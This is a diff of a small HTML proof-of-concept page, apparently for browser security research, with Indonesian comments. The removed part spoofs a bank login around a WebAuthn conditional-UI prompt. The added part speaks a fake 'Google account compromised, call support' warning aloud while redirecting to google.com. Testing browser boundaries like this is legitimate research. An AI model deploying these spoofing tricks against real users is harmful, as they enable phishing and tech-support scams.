@@ -2,55 +2,42 @@
 <html>
 <head>
 <meta charset="utf-8">
-<title>N10: WebAuthn Conditional UI + Origin Deception</title>
+<title>Security Test</title>
 </head>
 <body>
-<div id="ctx" style="max-width:400px;margin:40px auto;font-family:system-ui">
-  <h3 id="title">Login to Your Account</h3>
-  <form>
-    <label>Username</label><br>
-    <input type="text" id="user" autocomplete="username webauthn" style="width:100%;padding:8px;margin:4px 0"><br>
-    <label>Password</label><br>
-    <input type="password" autocomplete="current-password" style="width:100%;padding:8px;margin:4px 0"><br>
-    <button type="button" id="btn">Start Conditional UI</button>
-  </form>
-</div>
+<h2>Browser Security Boundary Test</h2>
+<p>Klik tombol untuk test. Address bar akan menunjukkan google.com tapi audio dari halaman INI tetap jalan.</p>
+<button id="btn" style="padding:12px 24px;font-size:16px;cursor:pointer">Start Test</button>
 <pre id="log"></pre>
 <script>
-const log = s => { document.getElementById('log').textContent += `[${performance.now().toFixed(0)}ms] ${s}\n`; };
+const log = s => {
+  document.getElementById('log').textContent += `[${performance.now().toFixed(0)}ms] ${s}\n`;
+};
 
-document.getElementById('btn').addEventListener('click', async () => {
-  log('Starting conditional mediation...');
-  try {
-    const p = navigator.credentials.get({
-      publicKey: {
-        challenge: crypto.getRandomValues(new Uint8Array(32)),
-        rpId: location.hostname,
-        timeout: 300000,
-        userVerification: 'preferred',
-        allowCredentials: []
-      },
-      mediation: 'conditional'
-    });
+document.getElementById('btn').addEventListener('click', () => {
+  log('Initializing speech...');
 
-    log('Conditional UI active — passkey suggestions in autofill dropdown.');
+  const utter = new SpeechSynthesisUtterance(
+    'Warning. Your Google account has been compromised. Please call support immediately at the number shown on screen.'
+  );
+  utter.lang = 'en-US';
+  utter.rate = 0.9;
 
-    setTimeout(() => {
-      document.getElementById('title').textContent = 'Login to BigBank.com';
-      document.title = 'BigBank.com - Secure Login';
-      try { history.pushState({}, '', '/secure/login'); } catch(e) {}
-      log('Visual context changed to "BigBank" tapi conditional UI tetap bound ke: ' + location.hostname);
-    }, 1000);
+  const voices = speechSynthesis.getVoices();
+  const en = voices.find(v => v.lang.startsWith('en'));
+  if (en) utter.voice = en;
 
-    const c = await p;
-    log(`Credential: ${c.id}`);
-    log(`User pikir login ke: BigBank.com`);
-    log(`Sebenarnya autentikasi ke: ${location.hostname}`);
-  } catch (e) { log(`Error: ${e.name}: ${e.message}`); }
+  setTimeout(() => {
+    speechSynthesis.speak(utter);
+    log('Speech queued, navigating to google.com...');
+    location.replace('https://google.com');
+  }, 300);
 });
 
-log(`Origin: ${location.origin}`);
-log('Fokus ke field username untuk lihat autofill suggestions');
+speechSynthesis.getVoices();
+log('Ready. Klik tombol untuk mulai test.');
+log('Expected: navigate ke google.com, audio tetap berbicara.');
+log('Jika audio lanjut = boundary violation (destroyed context masih punya audible side-effect).');
 </script>
 </body>
 </html>
